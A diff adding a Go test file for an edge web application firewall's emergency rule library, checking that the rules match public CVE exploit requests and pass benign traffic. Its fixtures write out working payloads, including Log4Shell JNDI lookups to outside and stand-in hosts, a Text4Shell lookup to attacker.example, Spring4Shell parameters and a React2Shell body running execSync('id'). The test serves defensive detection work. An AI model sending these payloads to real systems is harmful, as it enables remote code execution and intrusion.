@@ -1,0 +1,142 @@
+package edgewaf
+
+import (
+	"encoding/json"
+	"net/url"
+	"os"
+	"slices"
+	"strings"
+	"testing"
+
+	"github.com/onebox-faas/faas/pkg/api"
+	"github.com/onebox-faas/faas/pkg/gateway"
+)
+
+// emergencyLibraryPath is the starter set of WAF emergency rules operators
+// copy from (deploy/waf-emergency/README.md), relative to this package.
+const emergencyLibraryPath = "../../deploy/waf-emergency/library.json"
+
+func loadEmergencyLibrary(t testing.TB) api.EdgeWAFEmergencyRuleSet {
+	t.Helper()
+	raw, err := os.ReadFile(emergencyLibraryPath)
+	if err != nil {
+		t.Fatal(err)
+	}
+	dec := json.NewDecoder(strings.NewReader(string(raw)))
+	dec.DisallowUnknownFields()
+	var set api.EdgeWAFEmergencyRuleSet
+	if err := dec.Decode(&set); err != nil {
+		t.Fatalf("library: %v", err)
+	}
+	return set
+}
+
+func multipartSample(header map[string]string, uri, boundary string, parts [][2]string) gateway.WAFSample {
+	var b strings.Builder
+	for _, p := range parts {
+		b.WriteString("--" + boundary + "\r\nContent-Disposition: form-data; name=\"" + p[0] + "\"\r\n\r\n" + p[1] + "\r\n")
+	}
+	b.WriteString("--" + boundary + "--\r\n")
+	s := emergencySample(header, uri, b.String())
+	s.Header.Set("Content-Type", "multipart/form-data; boundary="+boundary)
+	return s
+}
+
+func jsonSample(uri, body string) gateway.WAFSample {
+	s := emergencySample(nil, uri, body)
+	s.Header.Set("Content-Type", "application/json")
+	return s
+}
+
+// adr: 20261202210153 — every rule in the starter library compiles, is in
+// observe (an operator blocks only after watching matches), matches the
+// public exploit for its CVE and leaves ordinary traffic alone.
+func TestEmergencyLibrary(t *testing.T) {
+	set := loadEmergencyLibrary(t)
+	if p := set.Validate(); p != nil {
+		t.Fatalf("library: %s", p.Detail)
+	}
+	for _, r := range set.Rules {
+		if r.Mode != api.EdgeWAFEmergencyModeObserve {
+			t.Errorf("%s: mode %s, want observe", r.ID, r.Mode)
+		}
+		if !strings.HasPrefix(r.Reference, "CVE-") {
+			t.Errorf("%s: reference %q is not a CVE", r.ID, r.Reference)
+		}
+	}
+	e, err := CompileEmergency(set)
+	if err != nil {
+		t.Fatal(err)
+	}
+	attacks := emergencyLibraryAttacks()
+	for name, tc := range attacks {
+		got, err := e.Check(tc.s, nil)
+		if err != nil {
+			t.Fatalf("%s: %v", name, err)
+		}
+		var ids []string
+		for _, m := range got {
+			ids = append(ids, m.Rule.ID)
+		}
+		if !slices.Contains(ids, tc.want) {
+			t.Errorf("%s: matched %v, want %s", name, ids, tc.want)
+		}
+	}
+
+	benign := emergencyLibraryBenign()
+	for name, s := range benign {
+		got, err := e.Check(s, nil)
+		if err != nil {
+			t.Fatalf("%s: %v", name, err)
+		}
+		if len(got) > 0 {
+			t.Errorf("%s: benign request matched %s", name, got[0].Rule.ID)
+		}
+	}
+}
+
+type emergencyAttack struct {
+	s    gateway.WAFSample
+	want string
+}
+
+// emergencyLibraryAttacks are public exploits for the library's CVEs, by the
+// rule each must match.
+func emergencyLibraryAttacks() map[string]emergencyAttack {
+	q := url.QueryEscape
+	rscBody := `{"then":"$1:__proto__:then","status":"resolved_model","reason":-1,"value":"{\"then\":\"$B1337\"}",` +
+		`"_response":{"_prefix":"process.mainModule.require('child_process').execSync('id');","_formData":{"get":"$1:constructor:constructor"}}}`
+	return map[string]emergencyAttack{
+		"log4shell user agent":    {emergencySample(map[string]string{"User-Agent": "${jndi:ldap://203.0.113.9:1389/a}"}, "/", ""), "GM-0001"},
+		"log4shell nested lookup": {emergencySample(nil, "/search?q="+q("${${lower:j}ndi:ldap://x/a}"), ""), "GM-0001"},
+		"log4shell json body":     {jsonSample("/api/login", `{"username":"${jndi:rmi://x/a}"}`), "GM-0001"},
+		"log4shell cookie":        {emergencySample(map[string]string{"Cookie": "session=${jndi:dns://x}"}, "/", ""), "GM-0001"},
+		"spring4shell":            {emergencySample(nil, "/greeting", "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di&x=1"), "GM-0002"},
+		"spring4shell query":      {emergencySample(nil, "/greeting?class.module.classLoader.URLs%5B0%5D=0", ""), "GM-0002"},
+		"text4shell":              {emergencySample(nil, "/render?tpl="+q("${script:javascript:java.lang.Runtime.getRuntime().exec('id')}"), ""), "GM-0003"},
+		"text4shell header":       {emergencySample(map[string]string{"X-Template": "${dns:address|attacker.example}"}, "/", ""), "GM-0003"},
+		"next middleware bypass":  {emergencySample(map[string]string{"X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"}, "/admin", ""), "GM-0004"},
+		"react2shell multipart": {multipartSample(map[string]string{"Next-Action": "x"}, "/", "----WebKitFormBoundaryx8jO2oVc6SWP3Sad",
+			[][2]string{{"0", rscBody}, {"1", `"$@0"`}}), "GM-0005"},
+	}
+}
+
+// emergencyLibraryBenign is ordinary traffic no library rule may match.
+func emergencyLibraryBenign() map[string]gateway.WAFSample {
+	q := url.QueryEscape
+	browser := map[string]string{
+		"User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/129.0.0.0 Safari/537.36",
+		"Accept":     "text/html,application/xhtml+xml",
+		"Cookie":     "_ga=GA1.1.1234567890.1697040000; session=eyJ1aWQiOjQyfQ.c2lnbmF0dXJl; theme=dark",
+	}
+	return map[string]gateway.WAFSample{
+		"page":                emergencySample(browser, "/", ""),
+		"template braces":     emergencySample(browser, "/docs?q="+q("${name} and ${greeting}"), ""),
+		"shell variable text": emergencySample(nil, "/snippets?code="+q("echo ${HOME} ${PATH}"), ""),
+		"class parameter":     emergencySample(nil, "/signup", "class=premium&module=billing&name=Ada"),
+		"form with dollars":   emergencySample(nil, "/checkout", "note="+q("costs $5: constructor kit")),
+		"react action":        multipartSample(map[string]string{"Next-Action": "7f3a"}, "/", "----b", [][2]string{{"1_name", "Ada"}, {"0", `["$K1"]`}}),
+		"json money":          jsonSample("/api/orders", `{"items":[{"sku":"A-100","price":"$12:99"}],"note":"$1 off: constructor sets"}`),
+		"url in query":        emergencySample(nil, "/go?next="+q("https://example.com/a?b=c#d"), ""),
+	}
+}
